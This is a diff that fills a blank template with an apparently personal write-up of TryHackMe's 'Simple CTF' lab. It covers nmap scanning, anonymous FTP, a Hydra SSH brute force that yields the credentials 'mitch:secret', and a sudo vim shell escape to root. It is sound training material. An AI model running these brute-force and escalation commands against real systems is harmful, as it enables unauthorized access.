@@ -1,46 +1,78 @@
-# <Machine Name>
+# Simple CTF
 
-| Field | Value |
-| --- | --- |
-| Platform | TryHackMe |
-| Difficulty | Easy |
-| Link | <room url> |
-| Plan phase | 1.2 Easy CTFs I |
-| Date | YYYY-MM-DD |
-| Time spent | ~ h |
+- **Platform:** TryHackMe
+- **Difficulty:** Easy
+- **Link:** https://tryhackme.com/room/easyctf
+- **Plan phase:** 1.2 Easy CTFs I
+- **Date:** 2026-12-09
+- **Time spent:** ~10min
 
-## Summary
-2-3 lines: what the box looks like and the full attack chain.
+## SUMMARY
+Linux box with FTP, HTTP and SSH on a non-standard port (2222). Anonymous FTP leaks a note revealing a username (mitch) and a weak, reused password. Brute-forcing SSH with Hydra gives a shell as mitch. A misconfigured sudo rule (vim as root, NOPASSWD) leads to root via GTFOBins.
 
-## Recon
+## RECON
+
 ```bash
-nmap -sC -sV -oN nmap/initial <IP>
-nmap -p- --min-rate 5000 -oN nmap/allports <IP>
+nmap -sC -sV <IP>
 ```
+
 **Open ports & services:**
 
 | Port | Service | Version | Notes |
 | --- | --- | --- | --- |
-| | | | |
+| 21 | FTP | vsftpd 3.0.3 | Anonymous login allowed |
+| 80 | HTTP | Apache 2.4.18 | robots.txt → /simple (CMS Made Simple) |
+| 2222 | SSH | OpenSSH 7.2p2 | Non-standard port |
 
-## Enumeration
-What you checked and what you found (directories, users, vulnerable versions).
+## ENUMERATION
+- Anonymous FTP login → `/pub/ForMitch.txt`
+- The note reveals: a user named **mitch** and a **weak password reused** for the system user
+- Web app on `/simple` is **CMS Made Simple**, vulnerable to SQL injection (CVE-2019-9053)
 
-## Initial Access (Foothold)
-The vulnerability exploited, how you spotted it, and the steps to get a shell.
+```bash
+ftp <IP>        # anonymous / (empty password)
+# passive -> ls -> get ForMitch.txt
+```
 
-## Privilege Escalation
-How you went from low-priv user to root / SYSTEM.
+## INITIAL ACCESS (FOOTHOLD)
+Knowing the username and that the password is weak, brute-forced SSH on port 2222:
 
-## Flags
-Don't paste flags in cleartext — just note where you found them.
-- [ ] user
-- [ ] root
+```bash
+hydra -l mitch -P /usr/share/wordlists/rockyou.txt ssh://<IP>:2222
+```
 
-## Lessons Learned
-- New technique or tool:
-- Mistake to avoid next time:
-- Add to Obsidian notes:
+Credentials found: `mitch:secret`. Logged in:
 
-## References
--
+```bash
+ssh mitch@<IP> -p 2222
+```
+
+User flag in `/home/mitch/user.txt`.
+
+## PRIVILEGE ESCALATION
+```bash
+sudo -l
+# (root) NOPASSWD: /usr/bin/vim
+```
+
+vim can spawn a shell; run as root it gives a root shell (GTFOBins):
+
+```bash
+sudo vim -c ':!/bin/bash'
+whoami   # root
+cat /root/root.txt
+```
+
+## FLAGS
+- [x] user → /home/mitch/user.txt
+- [x] root → /root/root.txt
+
+## LESSONS LEARNED
+- New technique or tool: Hydra for SSH brute force; GTFOBins to escalate from a sudo-allowed binary (vim).
+- Mistake to avoid next time: used the wrong wordlist path at first — rockyou.txt is in `/usr/share/wordlists/`.
+- Add to Obsidian notes: always check for services on non-standard ports (SSH on 2222); `sudo -l` → look the binary up on GTFOBins.
+
+## REFERENCES
+- https://tryhackme.com/room/easyctf
+- https://gtfobins.github.io/gtfobins/vim/
+- https://nvd.nist.gov/vuln/detail/CVE-2019-9053
